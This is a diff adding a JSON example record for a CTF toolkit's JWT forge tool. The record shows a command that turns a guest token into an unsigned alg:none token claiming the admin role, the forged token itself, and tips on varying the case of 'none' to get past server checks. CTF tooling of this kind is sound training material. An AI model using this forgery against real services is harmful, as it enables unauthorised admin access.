@@ -1,0 +1,14 @@
+{
+  "tool": "JWT forge (alg:none / resign)",
+  "tool_id": "crypto.jwt.forge",
+  "category": "Crypto",
+  "cli_command": "ctfkit-cli.exe run crypto.jwt.forge --text eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoidXNlciJ9.bVaFZOeMJOMU17kew-Lva1OzV8GmDp_QZpjbM0gjvdc --opt mode=none --opt payload={\"role\":\"admin\"}",
+  "ui_inputs": {
+    "Original JWT": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoidXNlciJ9.bVaFZOeMJOMU17kew-Lva1OzV8GmDp_QZpjbM0gjvdc",
+    "New signing mode": "none",
+    "Tamper claims (JSON, optional)": "{\"role\":\"admin\"}"
+  },
+  "stdout": "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJyb2xlIjoiYWRtaW4iLCJ1c2VyIjoiZ3Vlc3QifQ.\n\nalg:none forgery - header.alg is now \"none\" and the signature is empty.\nIf the server rejects it, also try opt header={\"alg\":\"None\"} or opt header={\"alg\":\"NONE\"} (some libraries only check case-insensitively, some do not).\n\nheader: {\"alg\":\"none\",\"typ\":\"JWT\"}\npayload: {\"role\":\"admin\",\"user\":\"guest\"}\n\n\n-- what this means --\n  * Read the first line as the answer and the rest as the working. If it contradicts what you expected, the input shape is the usual suspect.\n\n-- same command --\n  ctfkit-cli.exe run crypto.jwt.forge --text \"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjo…\" --opt mode=none --opt payload={\"role\":\"admin\"}\n",
+  "ok": true,
+  "notes": "JWT forge alg:none + role admin"
+}
